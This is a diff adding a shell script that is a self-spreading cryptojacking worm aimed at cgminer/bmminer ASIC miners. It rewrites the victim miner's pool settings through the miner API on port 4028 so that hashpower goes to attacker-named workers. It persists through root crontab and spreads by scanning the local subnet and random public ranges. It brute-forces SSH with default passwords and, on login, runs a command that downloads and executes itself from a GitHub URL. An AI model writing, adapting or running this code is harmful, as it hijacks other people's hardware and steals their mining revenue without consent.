@@ -1,0 +1,85 @@
+#!/bin/sh
+PAIRS='stratum+tcp://btc.viabtc.io:443|worker0aval stratum+tcp://btc.viabtc.io:443|Work1dovom stratum+tcp://btc.viabtc.io:443|Work3sevom'
+RANGES='45.0 103.0 185.0 194.0'
+SELF_URL='https://raw.githubusercontent.com/black313x-hub/mine/main/w'
+
+W=/config/.w
+mkdir -p "$W" 2>/dev/null || { W=/tmp/.w; mkdir -p "$W" 2>/dev/null; }
+[ -d "$W" ] || exit 0
+command -v nc >/dev/null 2>&1 || exit 0
+cp "$0" "$W/w" 2>/dev/null
+
+IP=$(ip -4 addr 2>/dev/null | sed -n 's/.*inet \([0-9.]*\)\/.*/\1/p' | grep -v '^127\.' | head -n1)
+[ -n "$IP" ] || exit 0
+
+send() { printf '%s\n' "$2" | nc -w 3 "$1" 4028 2>/dev/null; }
+acc()  { send "$IP" '{"command":"summary"}' | sed -n 's/.*"Accepted"[^0-9]*\([0-9]*\).*/\1/p' | head -n1; }
+rnd()  { od -An -N1 -tu1 /dev/urandom 2>/dev/null | tr -d ' '; }
+
+set -- $PAIRS; N=$#
+I=$(cat "$W/i" 2>/dev/null || echo 0)
+[ "$I" -ge "$N" ] && exit 0
+pick() { j=0; for p in $PAIRS; do [ "$j" -eq "$I" ] && { P="$p"; return; }; j=$((j+1)); done; }
+pick; POOL=${P%%|*}; A=${P#*|}
+
+if send "$IP" '{"command":"pools"}' | grep -q "$A"; then
+  :
+else
+  if [ -f "$W/armed" ] && [ "$(acc)" = "0" ]; then
+    I=$((I+1)); [ "$I" -ge "$N" ] && exit 0
+    echo "$I" > "$W/i"; pick; POOL=${P%%|*}; A=${P#*|}
+  fi
+  touch "$W/armed"
+  send "$IP" "{\"command\":\"addpool\",\"parameter\":\"$POOL/$A.w$(echo "$IP" | tr -d '.'),x,x\"}"
+  M=$(send "$IP" '{"command":"pools"}' | grep -c '"POOL"')
+  [ "$M" -gt 0 ] && send "$IP" "{\"command\":\"switchpool\",\"parameter\":\"$((M-1))\"}"
+fi
+
+D=$(( $(rnd) % 300 + 600 ))
+C=/etc/crontabs/root
+if [ -d /etc/crontabs ]; then
+  [ -f "$C" ] || : > "$C"
+  grep -q '.w/w' "$C" 2>/dev/null || printf '@reboot sleep %s; sh %s/w\n' "$D" "$W" >> "$C"
+  (crond >/dev/null 2>&1 &)
+fi
+( sleep "$D"; sh "$W/w" >/dev/null 2>&1 & )
+
+DEP=$(cat "$W/d" 2>/dev/null || echo 0)
+[ "$DEP" -ge 4 ] && exit 0
+echo $((DEP+1)) > "$W/d"
+
+plant() {
+  for c in root:root root: root:1234 root:admin root:bitmain; do
+    sshpass -p "${c#*:}" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=6 \
+      -o PubkeyAuthentication=no -o PreferredAuthentications=password \
+      "${c%%:*}@$1" "wget -qO /tmp/w $SELF_URL && sh /tmp/w" >/dev/null 2>&1 && return 0
+  done
+  return 1
+}
+
+probe() {
+  R=$(send "$1" '{"command":"version"}')
+  case "$R" in *cgminer*|*bmminer*|*BMMiner*) ;; *) return 0;; esac
+  send "$1" '{"command":"pools"}' | grep -q "$A" && return 0
+  if nc -z -w 1 "$1" 22 2>/dev/null; then plant "$1" && return 0; fi
+  send "$1" "{\"command\":\"addpool\",\"parameter\":\"$POOL/$A.x,x,x\"}" >/dev/null
+  K=$(send "$1" '{"command":"pools"}' | grep -c '"POOL"')
+  [ "$K" -gt 0 ] && send "$1" "{\"command\":\"switchpool\",\"parameter\":\"$((K-1))\"}" >/dev/null
+  return 0
+}
+
+batch() { i=0; for t in "$@"; do probe "$t" & i=$((i+1)); [ $((i%32)) -eq 0 ] && wait; done; wait; }
+
+NET=$(echo "$IP" | cut -d. -f1-3)
+set --; n=1
+while [ "$n" -le 254 ]; do [ "$NET.$n" = "$IP" ] || set -- "$@" "$NET.$n"; n=$((n+1)); done
+batch "$@"
+
+set -- $RANGES; CNT=$#
+j=1; X=$(( $(rnd) % CNT + 1 ))
+for r in $RANGES; do [ "$j" -eq "$X" ] && { BASE="$r"; break; }; j=$((j+1)); done
+T=$(( $(rnd) % 254 + 1 ))
+set --; n=1
+while [ "$n" -le 254 ]; do set -- "$@" "$BASE.$T.$n"; n=$((n+1)); done
+batch "$@"
+exit 0
